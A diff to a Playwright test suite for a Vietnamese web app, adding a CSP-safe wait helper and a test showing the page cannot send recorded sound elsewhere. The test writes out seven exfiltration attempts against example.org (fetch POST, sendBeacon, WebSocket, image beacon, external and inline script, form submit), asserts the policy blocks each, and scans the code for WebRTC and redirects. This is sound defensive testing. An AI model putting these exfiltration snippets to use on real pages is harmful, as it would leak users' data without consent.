@@ -19,6 +19,7 @@ import re
 import shutil
 import sys
 import threading
+import time
 from datetime import datetime, timedelta
 from functools import partial
 from http.server import SimpleHTTPRequestHandler, ThreadingHTTPServer
@@ -57,6 +58,15 @@ NO_CARD = """{
 
 
 # ---------------------------------------------------------------- the page and its visitor
+def until(page, words: str, arg=None, timeout: float = 30_000, **_) -> None:
+    """Playwright's own wait_for_function makes code out of text inside the page, which the page's rule (Content-Security-Policy) forbids there as for anybody."""
+    end = time.monotonic() + timeout / 1000
+    while not page.evaluate(words, arg):
+        if time.monotonic() > end:
+            raise AssertionError(f"not within {timeout / 1000:g} s: {words}")
+        page.wait_for_timeout(40)
+
+
 class Quiet(SimpleHTTPRequestHandler):
     def log_message(self, *a):
         pass
@@ -106,6 +116,7 @@ def visitor(engine, address):
         if extra:
             c.add_init_script(extra)
         page = c.new_page()
+        page.wait_for_function = partial(until, page)
         page.faults, page.address = [], start + at
         page.on("pageerror", lambda e: page.faults.append(f"error: {e}"))
         page.on("console", lambda m: m.type == "error" and LEFT not in m.text and page.faults.append(f"console: {m.text} {m.location.get('url', '')}"))
@@ -704,6 +715,42 @@ def test_a_keeper_with_hives_of_his_own_meets_his_day_first(visitor, tmp_path, s
     line.locator("a").click()
     expect(page.locator("[data-farm='own']")).to_have_attribute("aria-pressed", "true")
     expect(page.locator("[data-today-rows] > li", has_text="Mở ra xem").first).to_be_in_viewport()
+
+
+def test_the_browser_itself_lets_nothing_out(engine, address):
+    """The page says that no sound leaves the computer. Even code that wanted to send one could not: six roads to another site are shut by the page's own rule, and a strange
+    piece of code does not run at all. Two roads no such rule can shut: taking the whole page to another address, which the reader sees, and a call from machine to
+    machine (WebRTC). The page's own code uses neither."""
+    page = engine.new_context(locale="vi-VN", service_workers="block").new_page()
+    page.goto(address)
+    until(page, "document.querySelector('[data-today-rows]')?.children.length > 0")
+    got, shut = page.evaluate("""async () => {
+      const shut = [], far = 'https://example.org/', sound = new Blob([new Uint8Array(64)], { type: 'audio/wav' }), wait = (ms) => new Promise((r) => setTimeout(r, ms));
+      document.addEventListener('securitypolicyviolation', (e) => shut.push([e.effectiveDirective.replace(/-(elem|attr)$/, ''), e.disposition]));
+      const load = (e, put) => new Promise((yes, no) => { e.onload = yes; e.onerror = no; put(e); });
+      const roads = {
+        fetch: () => fetch(far, { method: 'POST', body: sound, mode: 'no-cors' }),
+        beacon: async () => { navigator.sendBeacon(far, sound); throw 0; },
+        socket: () => new Promise((yes, no) => { const s = new WebSocket('wss://example.org/'); s.onopen = yes; s.onerror = no; }),
+        picture: () => load(new Image(), (i) => { i.src = far + 'x.png?sound=1'; }),
+        script: () => load(document.createElement('script'), (s) => { s.src = far + 'x.js'; document.head.append(s); }),
+        form: async () => { const f = document.createElement('form'); f.action = far; f.method = 'post'; document.body.append(f); f.submit(); await wait(60); throw 0; },
+        inline: async () => { const s = document.createElement('script'); s.textContent = 'window.ran = 1'; document.head.append(s); await wait(60); if (!window.ran) throw 0; },
+      };
+      const got = {};
+      for (const [k, go] of Object.entries(roads)) {
+        const before = shut.length, through = await go().then(() => true, () => false);
+        await wait(60);
+        got[k] = through || shut.length === before;
+      }
+      return [got, shut];
+    }""")
+    page.context.close()
+    assert not any(got.values()), (got, shut)   # none got through, and each was stopped by the rule, not by a missing line
+    assert {how for _, how in shut} == {"enforce"} and {what for what, _ in shut} == {"connect-src", "img-src", "script-src", "form-action"}, shut
+    code = "".join(f.read_text(encoding="utf-8") for f in (ROOT / "web" / "static").rglob("*.js"))
+    assert "RTCPeerConnection" not in code
+    assert not re.search(r"(?<!layout\()\blocation\s*(\.href)?\s*=[^=]|location\.(assign|replace)\(|window\.open\(", code)   # layout(location = 0) is the language of graphics cards
 
 
 @pytest.mark.parametrize("size", [(1366, 768), (390, 844)], ids=["máy tính", "điện thoại"])
